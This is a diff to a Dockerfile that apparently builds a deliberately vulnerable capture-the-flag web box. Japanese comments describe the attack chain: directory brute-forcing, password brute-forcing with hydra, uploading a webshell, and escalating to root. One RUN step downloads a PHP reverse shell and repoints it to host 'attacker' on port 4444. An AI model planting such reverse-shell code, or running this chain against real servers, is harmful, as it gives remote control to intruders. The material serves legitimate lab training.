@@ -1,6 +1,6 @@
 # box1: 意図的に脆弱な古典 Web（Apache + PHP）。
-# 攻撃チェーン: gobuster で /admin_login 発見 → hydra でブルートフォース →
-#   ログイン後のアップロード機能 → /admin/uploads に shell.php を設置 →
+# 攻撃チェーン: gobuster で /backoffice 発見（デコイ /blog /news /careers に紛れる）→ hydra でブルートフォース →
+#   ログイン後のアップロード機能 → /backoffice/uploads に shell.php を設置 →
 #   直接アクセスで www-data シェル（案A）→ ソースの旧パスワード使い回しで SSH 権限昇格 → root.txt。
 FROM php:8.2-apache
 
@@ -35,11 +35,11 @@ COPY src/ /var/www/html/
 COPY apache-lab.conf /etc/apache2/conf-enabled/lab.conf
 COPY lab-entrypoint.sh /usr/local/bin/lab-entrypoint.sh
 RUN chmod +x /usr/local/bin/lab-entrypoint.sh \
-    && mkdir -p /var/www/html/admin/uploads
-RUN curl -fSsL -o /var/www/html/admin/uploads/Mangaichi.php https://github.com/pentestmonkey/php-reverse-shell/raw/master/php-reverse-shell.php \
-    && sed -i -e 's/127.0.0.1/attacker/' /var/www/html/admin/uploads/Mangaichi.php \
-    && sed -i -e 's/port = 1234/port = 4444/' /var/www/html/admin/uploads/Mangaichi.php 
-RUN chown -R www-data:www-data /var/www/html/admin/uploads
+    && mkdir -p /var/www/html/backoffice/uploads
+RUN curl -fSsL -o /var/www/html/backoffice/uploads/shell.php https://github.com/pentestmonkey/php-reverse-shell/raw/master/php-reverse-shell.php \
+    && sed -i -e 's/127.0.0.1/attacker/' /var/www/html/backoffice/uploads/shell.php \
+    && sed -i -e 's/port = 1234/port = 4444/' /var/www/html/backoffice/uploads/shell.php
+RUN chown -R www-data:www-data /var/www/html/backoffice/uploads
 
 EXPOSE 80 22
 # sshd を起動してから apache を前面で走らせる
